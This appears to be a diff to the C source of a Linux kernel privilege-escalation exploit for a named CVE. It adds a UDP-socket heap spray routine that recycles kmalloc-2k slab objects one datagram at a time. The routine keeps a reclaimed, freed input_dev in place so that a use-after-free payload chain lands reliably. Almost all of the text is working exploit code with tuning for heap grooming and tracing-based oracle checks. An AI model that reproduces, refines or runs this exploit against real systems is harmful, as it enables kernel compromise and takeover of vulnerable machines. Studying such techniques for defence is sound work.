@@ -1797,6 +1797,10 @@ static void build_chain_payload(unsigned char *buf, unsigned long long base,
 /* kmem-2k reclaim payload: starts the chain from the pad report. */
 static int g_spray_udp;
 static struct sockaddr_in g_spray_sa[64];
+/* Datagrams queued per UDP spray socket.  Used to recycle the queue one
+ * skb at a time so a kmalloc-2k slab block never becomes completely empty
+ * and gets returned to the page allocator between chain writes. */
+static long g_spray_q[64];
 
 static void build_chain_uaf(unsigned char *buf, size_t len,
                             unsigned long long base) {
@@ -1867,6 +1871,7 @@ static int spray_setup(void) {
      * free-CPU local phase plus the all-CPU chunks and fallback. */
     int rcv = 2097152;
     g_spray_udp = getenv("CVE99491_SPRAY_UDP") != NULL;
+    memset(g_spray_q, 0, sizeof(g_spray_q));
     for (int p = 0; p < (int)g_prof.spray_pairs; p++) {
         spray_fd[p][0] = spray_fd[p][1] = -1;
         if (g_spray_udp) {
@@ -1978,6 +1983,8 @@ static int spray_fire(long n, const unsigned char *buf) {
                 sched_setaffinity(0, sizeof(saved), &saved);
                 return -1;
             }
+            if (g_spray_udp)
+                g_spray_q[p]++;
         }
     }
     sched_setaffinity(0, sizeof(saved), &saved);
@@ -2013,7 +2020,50 @@ static void spray_drain(void) {
             if (n <= 0)
                 break;
         }
+        if (g_spray_udp)
+            g_spray_q[p] = 0;
     }
+}
+
+/* Replace every queued UDP datagram while keeping the kmalloc-2k slab
+ * blocks alive.  Draining all sockets first can empty the 16-object
+ * kmalloc-2k slab that holds the reclaimed input_dev and return it to the
+ * page allocator, so the next spray may never see that address again.
+ * Here one datagram is received and one fresh datagram is sent on the same
+ * socket back-to-back, keeping the slab population stable; the freed slot
+ * is at the top of the CPU freelist and the immediate send reuses it. */
+static int spray_recycle_all(const unsigned char *buf) {
+    static unsigned char tmp[65536];
+    long maxq = 0;
+    int p;
+
+    if (!g_spray_udp)
+        return -1;
+    for (p = 0; p < (int)g_prof.spray_pairs; p++)
+        if (g_spray_q[p] > maxq)
+            maxq = g_spray_q[p];
+    for (long round = 0; round < maxq; round++) {
+        for (p = 0; p < (int)g_prof.spray_pairs; p++) {
+            int fd = spray_fd[p][0];
+            ssize_t n, wr;
+
+            if (fd < 0 || g_spray_q[p] <= 0)
+                continue;
+            n = recv(fd, tmp, sizeof(tmp), MSG_DONTWAIT);
+            if (n <= 0) {
+                g_spray_q[p] = 0;
+                continue;
+            }
+            wr = sendto(fd, buf, g_prof.spray_len, 0,
+                        (struct sockaddr *)&g_spray_sa[p],
+                        sizeof(g_spray_sa[p]));
+            if (wr != (ssize_t)g_prof.spray_len) {
+                perror("spray recycle");
+                return -1;
+            }
+        }
+    }
+    return 0;
 }
 
 /* --- anchor setup/leak helpers --------------------------------------- */
@@ -2209,6 +2259,7 @@ static int spray_local(long n, const unsigned char *buf) {
                            (struct sockaddr *)&g_spray_sa[k],
                            sizeof(g_spray_sa[k])) < 0)
                     return -1;
+                g_spray_q[k]++;
             } else if (send(spray_fd[k][0], buf, g_prof.spray_len, 0) < 0) {
                 return -1;
             }
@@ -2697,7 +2748,6 @@ static int pchain_re(struct pchain *pc, unsigned long long target,
      * post-drain window before the spray stays as short as possible. */
     if (pc->oracle_live && pc->touch_known)
         trace_reset();
-    spray_drain();
     build_chain_uaf(sp, g_prof.spray_len, pc->base);
     if (pc->oracle_live && pc->touch_known) {
         /* Every pad retrigger is preceded by an oracle-confirmed skb at
@@ -2712,6 +2762,20 @@ static int pchain_re(struct pchain *pc, unsigned long long target,
             cap = (long)g_prof.spray_burst_min;
         if (trace_wr(TR_PATH "/tracing_on", "1") != 0)
             goto out;
+        if (g_spray_udp) {
+            for (int qp = 0; qp < (int)g_prof.spray_pairs; qp++)
+                total += g_spray_q[qp];
+            if (spray_recycle_all(sp) < 0) {
+                trace_wr(TR_PATH "/tracing_on", "0");
+                goto out;
+            }
+            hit = oracle_spray_match(pc->touch_dev, -1);
+            if (!hit && total < cap &&
+                trace_wr(TR_PATH "/tracing_on", "1") != 0)
+                goto out;
+        } else {
+            spray_drain();
+        }
         while (!hit && total < cap) {
             long k = (long)g_prof.spray_burst_step;
 
@@ -2747,6 +2811,8 @@ static int pchain_re(struct pchain *pc, unsigned long long target,
          * refire that lands on any round gets its chain walk from that
          * round's trigger. */
         unsigned char rep[2] = { 0x02, 0x02 };
+
+        spray_drain();
         int rounds = (int)g_prof.spray_respray_rounds;
 
         if (rounds < 1)
@@ -2796,7 +2862,11 @@ static int pc_write(struct pchain *pc, unsigned long long target,
         g_outq_primed = 1;
     }
     int rc = pchain_re(pc, target, EV_PWR, ecode, evalue, spray_n);
-    spray_drain();
+    /* Oracle-backed runs keep the queue so the next pchain_re can recycle
+     * it one skb at a time without dropping the slab block to the page
+     * allocator.  The blind pad-only fallback still drains. */
+    if (!(pc->oracle_live && pc->touch_known))
+        spray_drain();
     return rc;
 }
 
